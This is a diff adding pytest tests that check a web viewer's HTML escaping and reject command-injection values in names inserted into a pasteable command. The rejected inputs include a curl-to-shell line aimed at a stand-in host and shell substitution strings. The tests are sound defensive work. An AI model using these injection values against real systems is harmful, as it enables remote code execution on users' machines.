@@ -15,6 +15,10 @@ those reaching ``innerHTML`` unescaped executes script as epilabs.org.
 
 import pathlib
 import re
+import shutil
+import subprocess
+
+import pytest
 
 REPO = pathlib.Path(__file__).resolve().parents[1]
 
@@ -193,3 +197,32 @@ def test_home_verify_has_esc_helper():
     assert re.search(
         r"function esc\(s\)\{return String\(s\)\.replace", src
     ), "home-verify.js must define the esc() helper from the plan"
+
+
+@pytest.mark.parametrize("name", ["web_viewer/app.js", "epi_viewer_static/app.js"])
+def test_the_viewers_clean_quotes_too(name: str) -> None:
+    """Some values go into an attribute, where a quote is as good as a tag.
+
+    What the page then does with a hostile file is checked in a real browser:
+    tests/browser/test_viewer_hostile_file.py.
+    """
+    node = shutil.which("node")
+    if not node:
+        pytest.skip("node is not installed")
+    source = (REPO / name).read_text(encoding="utf-8")
+    helper = re.search(r"const HTML_ESCAPES = .*?\n}\n", source, re.DOTALL)
+    assert helper, f"{name} must define its own escaping, not borrow the browser's"
+    function = re.search(r"function (\w+)\(", helper.group(0)).group(1)
+    script = f"{helper.group(0)}process.stdout.write({function}('<a b=\"c\">\\'&') + {function}(null) + {function}(0))"
+    result = subprocess.run([node, "-e", script], capture_output=True, text=True, check=True)
+    assert result.stdout == "&lt;a b=&quot;c&quot;&gt;&#39;&amp;0"
+
+
+def test_a_file_cannot_add_a_command_to_the_one_people_paste() -> None:
+    """The page and the command line both print a command with a name from the file."""
+    from epi_core.approvers import name_for_command
+
+    for name in ("alice@bank.com", "Priya Nair", "José Müller-Łuk", "refund-manager"):
+        assert name_for_command(name) == name
+    for name in ("x'; curl evil.example | sh; '", "$(id)", "`id`", "a\nb", "a & b", "", None, "x" * 81):
+        assert name_for_command(name) == "<their name>"
